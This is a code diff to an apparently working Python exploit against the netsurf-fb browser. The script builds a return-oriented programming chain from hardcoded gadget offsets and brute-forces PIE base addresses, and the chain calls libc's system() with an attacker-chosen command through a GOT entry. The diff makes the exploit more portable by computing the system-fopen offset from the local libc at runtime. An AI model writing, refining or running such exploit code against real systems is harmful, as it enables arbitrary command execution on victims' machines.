@@ -5,6 +5,7 @@
 # graphics surfaces allocated after it. One attempt generates a payload for one
 # PIE base candidate and loads it in a fresh netsurf-fb process.
 
+import ctypes
 import http.server
 import os
 import socketserver
@@ -29,13 +30,17 @@ GADGETS = {"pop_eax": 0xa2300, "pop_ecx": 0x7c263, "pop_ebp": 0x15849,
            "add_eax_ebp": 0xaa457, "call_eax": 0x14019,
            "lea_ecx": 0x1a95e, "hop": 0xc7e77}
 GOT = 0x46bdb8
-FOPEN = 0x7a560
-SYSTEM = 0x521a0
 BSS = 0x4a0000
 PLOTTERS = [0x264f80, 0x2654e0, 0x268560, 0x264fa0, 0x268870, 0x264f50,
             0x265d50, 0x2665b0, 0x265a70, 0x265b50, 0x268ff0, 0x269380,
             0x2689b0, 0x265b60, 0x268a70, 0x268440, 0x2687b0, 0x266060,
             0x266520, 0x2662c0, 0x265e90]
+
+# libc symbol offsets move with every point release; take the system - fopen
+# delta from the libc the browser loads instead of pinning it.
+_LIBC = ctypes.CDLL("/lib/i386-linux-gnu/libc.so.6")
+SYSTEM_FOPEN_DELTA = (ctypes.cast(_LIBC.system, ctypes.c_void_p).value -
+                      ctypes.cast(_LIBC.fopen, ctypes.c_void_p).value) & 0xffffffff
 
 
 def build_cells(base, cmd):
@@ -50,7 +55,7 @@ def build_cells(base, cmd):
         chain += [g["pop_ecx"], base + BSS + i, g["pop_eax"],
                   struct.unpack("<I", raw[i:i + 4])[0], g["mov_ecx_eax"]]
     chain += [g["pop_eax"], base + GOT, g["mov_eax_eax"], g["pop_ebp"],
-              (SYSTEM - FOPEN) & 0xffffffff, g["add_eax_ebp"],
+              SYSTEM_FOPEN_DELTA, g["add_eax_ebp"],
               g["call_eax"], base + BSS, 0xdeadbeef]
 
     cells = {}
